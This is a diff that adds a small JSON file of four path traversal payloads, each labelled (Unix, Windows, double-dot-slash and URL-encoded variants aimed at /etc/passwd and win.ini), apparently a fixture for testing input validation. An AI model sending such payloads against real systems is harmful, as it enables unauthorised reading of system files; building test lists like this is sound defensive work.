@@ -1,0 +1,6 @@
+[
+  { "payload": "../../etc/passwd",        "description": "Unix path traversal" },
+  { "payload": "..\\..\\windows\\win.ini","description": "Windows path traversal" },
+  { "payload": "....//....//etc/passwd",  "description": "Double-dot-slash variant" },
+  { "payload": "%2e%2e%2f%2e%2e%2fetc%2fpasswd", "description": "URL-encoded traversal" }
+]
